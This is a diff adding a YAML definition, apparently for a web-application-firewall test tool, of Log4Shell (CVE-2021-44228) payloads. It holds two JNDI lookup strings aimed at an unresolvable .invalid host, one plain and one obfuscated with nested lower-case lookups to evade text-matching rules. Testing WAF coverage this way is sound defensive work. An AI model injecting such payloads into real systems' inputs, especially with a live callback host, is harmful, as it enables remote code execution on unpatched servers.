@@ -1,0 +1,18 @@
+name: "LOG4SHELL"
+description: >
+  Log4Shell (CVE-2021-44228): a JNDI lookup string that Apache Log4j 2
+  before 2.15.0 resolves when it logs it. The lookup points at
+  wafmap.invalid, a name that never resolves (RFC 2606), so even an
+  unpatched server has nothing to connect to: this only tests whether
+  the WAF blocks the string.
+cwe: "Expression Language Injection (CWE-917)"
+mitre_ttps:
+  - "T1190: Exploit Public-Facing Application"
+payloads:
+  - id: jndi_ldap
+    payload: "${jndi:ldap://wafmap.invalid/a}"
+    description: Plain JNDI LDAP lookup, as in the first public reports (CVE-2021-44228).
+
+  - id: jndi_lower_lookup
+    payload: "${${lower:j}ndi:${lower:l}dap://wafmap.invalid/a}"
+    description: The same lookup with nested lower-case lookups, a variant seen days after disclosure to slip past plain-text rules.
